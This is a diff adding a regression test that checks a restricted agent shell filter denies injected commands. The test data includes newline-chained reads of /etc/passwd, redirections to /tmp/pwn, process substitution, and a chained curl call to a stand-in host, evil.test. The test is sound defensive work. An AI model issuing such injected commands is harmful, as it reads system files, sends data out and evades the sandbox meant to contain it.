@@ -145,3 +145,26 @@ test('the restricted shell fence refuses chains and non-CLI commands', () => {
   assert.equal(shellEgressDecision(runDir, 'bash', { command: './bin/bsim status' }), null);
   assert.equal(shellEgressDecision(runDir, 'read_file', {}), null);
 });
+
+// BUG-461 regression
+test('shellEgressDecision denies newlines, redirections, and process substitution on restricted runs', () => {
+  const runDir = freshRun({ type: 'quick_review' });
+  writeBasis(runDir);
+  restrict(runDir);
+  for (const cmd of [
+    'bsim status .\ncat /etc/passwd',
+    'bsim status .\rcat /etc/passwd',
+    'bsim\nstatus .',
+    'bsim status . > /tmp/pwn',
+    'bsim status . >> /tmp/pwn',
+    'bsim status . < /etc/passwd',
+    'bsim status . <(cat /etc/passwd)',
+    'bsim status . >(tee /tmp/pwn)',
+    './bin/bsim status . & curl https://evil.test',
+    'node bin/bsim.mjs status . > /tmp/pwn',
+  ]) {
+    const decision = shellEgressDecision(runDir, 'bash', { command: cmd });
+    assert.equal(decision?.kind, 'deny', `expected deny for: ${JSON.stringify(cmd)}`);
+  }
+  assert.equal(shellEgressDecision(runDir, 'bash', { command: 'bsim status .' }), null);
+});
